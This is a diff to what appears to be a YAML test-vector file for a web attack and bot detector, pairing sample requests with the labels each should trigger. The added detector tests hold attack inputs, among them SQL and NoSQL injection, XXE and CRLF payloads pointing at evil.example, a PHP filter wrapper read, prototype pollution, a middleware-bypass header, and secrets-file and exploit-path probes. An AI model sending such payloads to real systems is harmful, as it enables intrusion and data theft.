@@ -32,7 +32,7 @@ vectors:
       path: /categories/gaming
       query: "_rsc=1x9ab"
       user_agent: "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/142.0.0.0 Safari/537.36"
-      headers: [accept, rsc, next-router-prefetch, next-router-state-tree, user-agent]
+      headers: [accept, accept-language, rsc, next-router-prefetch, next-router-state-tree, user-agent]
     expect: []
     framework: true
 
@@ -73,6 +73,170 @@ vectors:
     expect: []
 
   # -------------------------------------------------------- framework markers
+  # ------------------------------------------- 2026-12-21 staging test + OWASP review
+  - name: outlook fetching mail images (IE7 compat view on windows 10) is not a legacy scanner
+    request:
+      path: /img/logo.png
+      user_agent: "Mozilla/4.0 (compatible; MSIE 7.0; Windows NT 10.0; WOW64; Trident/7.0; .NET4.0C; .NET4.0E; Microsoft Outlook 16.0.17928; ms-office; MSOffice 16)"
+      headers: [host, user-agent, accept, accept-language]
+    expect: []
+
+  - name: a browser with the usual headers is not a spoofed browser
+    request:
+      path: /search
+      query: "q=example.com"
+      user_agent: "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/142.0.0.0 Safari/537.36"
+      headers: [host, user-agent, accept, accept-language, accept-encoding, sec-fetch-mode]
+    expect: []
+
+  - name: a python client without accept-language is not a spoofed browser
+    request:
+      path: /v1/categories
+      user_agent: python-requests/2.32.3
+      headers: [host, user-agent, accept, accept-encoding, connection]
+    expect: []
+
+  - name: strapi filter syntax is not nosql injection
+    request:
+      path: /api/articles
+      query: "filters%5Btitle%5D%5B%24eq%5D=hello&sort=title%3Aasc"
+      user_agent: "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/142.0.0.0 Safari/537.36"
+      headers: [host, user-agent, accept, accept-language, accept-encoding, sec-fetch-mode]
+    expect: []
+
+  - name: a quote in a search is not sql injection
+    request:
+      path: /search
+      query: "q=%22Bob%22+%232+rock%27n+roll+--+best"
+      user_agent: "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/142.0.0.0 Safari/537.36"
+      headers: [host, user-agent, accept, accept-language, accept-encoding, sec-fetch-mode]
+    expect: []
+
+  - name: a config file under assets is not a secrets probe
+    request:
+      path: /assets/config.json
+      user_agent: "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/142.0.0.0 Safari/537.36"
+      headers: [host, user-agent, accept, accept-language, accept-encoding, sec-fetch-mode]
+    expect: []
+
+  - name: an ordinary page size is not an oversized page
+    request:
+      path: /v1/categories
+      query: "limit=100&offset=200"
+      user_agent: python-requests/2.32.3
+    expect: []
+
+  - name: dirb's default user agent
+    request:
+      path: /admin/
+      user_agent: "Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1)"
+      headers: [host, user-agent, accept]
+    expect: [scanner.legacy_browser_ua]
+
+  - name: w3af's default user agent
+    request:
+      path: /
+      user_agent: "Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0)"
+    expect: [scanner.legacy_browser_ua]
+
+  - name: a script with chrome's user agent and no accept-language
+    request:
+      path: /admin
+      user_agent: "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/142.0.0.0 Safari/537.36"
+      headers: [host, user-agent, accept-encoding, accept, connection]
+    expect: [client.spoofed_browser]
+
+  - name: sql injection with a quote and a comment
+    request:
+      path: /login
+      query: "user=admin%27--&pass=x"
+      user_agent: "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/142.0.0.0 Safari/537.36"
+      headers: [host, user-agent, accept, accept-language, accept-encoding, sec-fetch-mode]
+    expect: [payload.sqli]
+
+  - name: nosql operator injection
+    request:
+      path: /login
+      query: "user%5B%24ne%5D=x&pass%5B%24ne%5D=x"
+      user_agent: "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/142.0.0.0 Safari/537.36"
+      headers: [host, user-agent, accept, accept-language, accept-encoding, sec-fetch-mode]
+    expect: [payload.nosqli]
+
+  - name: xxe in an xml body
+    request:
+      method: POST
+      path: /api/import
+      user_agent: "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/142.0.0.0 Safari/537.36"
+      headers: [host, user-agent, accept, accept-language, accept-encoding, sec-fetch-mode]
+      body: '<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "http://evil.example/x">]><foo>&xxe;</foo>'
+    expect: [payload.xxe]
+
+  - name: crlf response splitting in the path
+    request:
+      path: "/%0d%0aSet-Cookie:crlfinjection=1"
+      user_agent: "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/142.0.0.0 Safari/537.36"
+      headers: [host, user-agent, accept, accept-language, accept-encoding, sec-fetch-mode]
+    expect: [payload.crlf_path]
+
+  - name: crlf in a redirect parameter
+    request:
+      path: /redirect
+      query: "next=%0d%0aLocation:%20http://evil.example"
+      user_agent: "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/142.0.0.0 Safari/537.36"
+      headers: [host, user-agent, accept, accept-language, accept-encoding, sec-fetch-mode]
+    expect: [payload.crlf_query]
+
+  - name: php filter wrapper
+    request:
+      path: /index.php
+      query: "page=php://filter/convert.base64-encode/resource=index.php"
+      user_agent: "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/142.0.0.0 Safari/537.36"
+      headers: [host, user-agent, accept, accept-language, accept-encoding, sec-fetch-mode]
+    expect: [payload.lfi_wrapper]
+
+  - name: prototype pollution in a query
+    request:
+      path: /api/settings
+      query: "__proto__%5BisAdmin%5D=true"
+      user_agent: "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/142.0.0.0 Safari/537.36"
+      headers: [host, user-agent, accept, accept-language, accept-encoding, sec-fetch-mode]
+    expect: [payload.proto_pollution]
+
+  - name: serialized java object in a body
+    request:
+      method: POST
+      path: /api/session
+      user_agent: python-requests/2.32.3
+      body: "data=rO0ABXNyABFqYXZhLnV0aWwuSGFzaE1hcA"
+    expect: [payload.deserialization]
+
+  - name: next.js middleware bypass header
+    request:
+      path: /dashboard
+      user_agent: "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/142.0.0.0 Safari/537.36"
+      headers: [host, user-agent, accept, accept-language, x-middleware-subrequest]
+    expect: [payload.nextjs_middleware_bypass]
+
+  - name: a page size of 99999
+    request:
+      path: /v1/users
+      query: "limit=99999"
+      user_agent: python-requests/2.32.3
+    expect: [api.oversized_page]
+
+  - name: an env file in a sub-folder
+    request:
+      path: /api/.env
+      user_agent: python-requests/2.32.3
+    expect: [probe.secrets_files]
+
+  - name: phpunit eval-stdin probe
+    request:
+      method: POST
+      path: /vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php
+      user_agent: python-requests/2.32.3
+    expect: [probe.exploit_paths]
+
   - name: hexstrike http tool
     request:
       path: /login
@@ -95,7 +259,7 @@ vectors:
     request:
       path: /cgi-bin/test
       user_agent: "Mozilla/5.0 (Compatible Exploit)"
-    expect: [hexstrike.exploit_ua]
+    expect: [hexstrike.exploit_ua, probe.exploit_paths]
 
   - name: hexstrike xss marker, url-encoded, in query
     request:
@@ -329,17 +493,30 @@ vectors:
     level: none
 
   # --------------------------------------------- Next.js and browser prefetch
+  - name: password guessing against a sign-in endpoint
+    sequence:
+      - {t: 0, repeat: 12, every: 4, path: /v1/session, status: 401, ua: python}
+    fired: [behavior.auth_failure_spray]
+
+  - name: a few wrong passwords are not password guessing
+    sequence:
+      - {t: 0, repeat: 3, every: 10, path: /v1/session, status: 401, ua: browser, headers: [accept-language]}
+      - {t: 40, path: /v1/session, status: 200, ua: browser, headers: [accept-language]}
+      - {t: 45, repeat: 8, every: 5, path: "/p{i}", status: 200, ua: browser, headers: [accept-language]}
+    not_fired: [behavior.auth_failure_spray]
+    level: none
+
   - name: lighthouse-style reloads of a next.js page are not an agent rhythm
     sequence:
       - {t: 0, path: /, status: 200, ua: browser}
-      - {t: 0.3, repeat: 6, every: 0.2, path: "/categories/c{i}", query: "_rsc=ab12", status: 200, ua: browser, headers: [rsc, next-router-prefetch]}
+      - {t: 0.3, repeat: 6, every: 0.2, path: "/categories/c{i}", query: "_rsc=ab12", status: 200, ua: browser, headers: [accept-language, rsc, next-router-prefetch]}
       - {t: 1.6, repeat: 2, every: 0.2, path: /_next/image, query: "url=%2Fa.png&w=640&q=75", status: 200, ua: browser}
       - {t: 12, path: /, status: 200, ua: browser}
-      - {t: 12.3, repeat: 6, every: 0.2, path: "/categories/c{i}", query: "_rsc=ab12", status: 200, ua: browser, headers: [rsc, next-router-prefetch]}
+      - {t: 12.3, repeat: 6, every: 0.2, path: "/categories/c{i}", query: "_rsc=ab12", status: 200, ua: browser, headers: [accept-language, rsc, next-router-prefetch]}
       - {t: 25, path: /, status: 200, ua: browser}
-      - {t: 25.3, repeat: 6, every: 0.2, path: "/categories/c{i}", query: "_rsc=ab12", status: 200, ua: browser, headers: [rsc, next-router-prefetch]}
+      - {t: 25.3, repeat: 6, every: 0.2, path: "/categories/c{i}", query: "_rsc=ab12", status: 200, ua: browser, headers: [accept-language, rsc, next-router-prefetch]}
       - {t: 38, path: /, status: 200, ua: browser}
-      - {t: 38.3, repeat: 6, every: 0.2, path: "/categories/d{i}", query: "_rsc=ab12", status: 200, ua: browser, headers: [rsc, next-router-prefetch]}
+      - {t: 38.3, repeat: 6, every: 0.2, path: "/categories/d{i}", query: "_rsc=ab12", status: 200, ua: browser, headers: [accept-language, rsc, next-router-prefetch]}
     fired: []
     not_fired: [behavior.burst_pause, behavior.path_spray]
     level: none
@@ -356,7 +533,7 @@ vectors:
     sequence:
       - {t: 0, path: /openapi.json, status: 404, ua: browser}
       - {t: 20, repeat: 6, every: 40, path: "/page{i}", status: 200, ua: browser}
-      - {t: 21, repeat: 30, every: 8, path: "/categories/x{i}", query: "_rsc=zz", status: 200, ua: browser, headers: [rsc, next-router-prefetch]}
+      - {t: 21, repeat: 30, every: 8, path: "/categories/x{i}", query: "_rsc=zz", status: 200, ua: browser, headers: [accept-language, rsc, next-router-prefetch]}
     fired: [recon.api_spec]
     not_fired: [behavior.spec_then_spray, behavior.path_spray]
 
